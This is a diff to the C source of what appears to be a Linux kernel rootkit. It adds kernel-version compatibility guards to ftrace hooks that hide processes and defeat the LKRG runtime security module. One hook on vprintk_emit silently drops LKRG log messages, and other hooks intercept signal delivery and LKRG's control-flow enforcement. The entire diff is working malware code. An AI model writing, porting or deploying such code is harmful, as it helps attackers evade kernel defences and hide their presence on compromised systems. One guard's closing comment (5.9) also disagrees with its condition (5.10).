@@ -2,7 +2,12 @@
 #include "../ftrace/ftrace_helper.h"
 #include "../include/hidden_pids.h"
 #include "../include/lkrg_bypass.h"
+#include <linux/version.h>
 
+/* copy_from_kernel_nofault() added in 5.8; earlier kernels use probe_kernel_read() */
+#if LINUX_VERSION_CODE < KERNEL_VERSION(5,8,0)
+#define copy_from_kernel_nofault(dst, src, size) probe_kernel_read(dst, src, size)
+#endif
 static atomic_t hooks_active = ATOMIC_INIT(0);
 static atomic_t umh_bypass_active = ATOMIC_INIT(0);
 static struct notifier_block module_notifier;
@@ -282,6 +287,14 @@ static notrace bool should_filter_log(const char *msg)
     return false;
 }
 
+/*
+ * vprintk_emit() 3rd arg changed in kernel 5.10:
+ *   <5.10 : vprintk_emit(facility, level, const char *dict, size_t dictlen, fmt, args)
+ *   >=5.10: vprintk_emit(facility, level, const struct dev_printk_info *dev_info, fmt, args)
+ * On <5.10 we skip this LKRG log filter; clear_taint_dmesg.c's dmesg read
+ * filter still scrubs LKRG messages from userspace reads.
+ */
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(5,10,0)
 static asmlinkage int (*orig_vprintk_emit)(int facility, int level,
     const struct dev_printk_info *dev_info, const char *fmt, va_list args) = NULL;
 
@@ -292,13 +305,13 @@ static notrace asmlinkage int hook_vprintk_emit(int facility, int level,
     va_list args_copy;
     bool filter = false;
     int len = 0;
-    
-    if (!orig_vprintk_emit || !fmt) 
+
+    if (!orig_vprintk_emit || !fmt)
         return orig_vprintk_emit ? orig_vprintk_emit(facility, level, dev_info, fmt, args) : 0;
-    
+
     if (!strstr(fmt, "LKRG") && !strstr(fmt, "lkrg") && !strstr(fmt, "p_lkrg"))
         return orig_vprintk_emit(facility, level, dev_info, fmt, args);
-    
+
     spin_lock_irqsave(&lkrg_log_lock, flags);
     va_copy(args_copy, args);
     len = vsnprintf(lkrg_log_buf, sizeof(lkrg_log_buf) - 1, fmt, args_copy);
@@ -306,10 +319,11 @@ static notrace asmlinkage int hook_vprintk_emit(int facility, int level,
     lkrg_log_buf[sizeof(lkrg_log_buf) - 1] = '\0';
     filter = should_filter_log(lkrg_log_buf);
     spin_unlock_irqrestore(&lkrg_log_lock, flags);
-    
+
     if (filter) return len;
     return orig_vprintk_emit(facility, level, dev_info, fmt, args);
 }
+#endif /* LINUX_VERSION_CODE >= 5.9 */
 
 static int (*orig_send_sig_info)(int sig, struct kernel_siginfo *info,
     struct task_struct *p) = NULL;
@@ -420,7 +434,9 @@ static notrace int hook_p_ed_enforce_pcfi(struct task_struct *task, void *orig,
 }
 
 static struct ftrace_hook lkrg_hooks[] = {
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(5,10,0)
     HOOK("vprintk_emit",                          hook_vprintk_emit,                      &orig_vprintk_emit),
+#endif
     /* UMH hooks RESTORED: the oops was traced to the NO_WAIT + static
      * argv variants, NOT the hooks themselves. With the exact upstream
      * pattern (stack cmd + WAIT_PROC) these hooks work — upstream ran
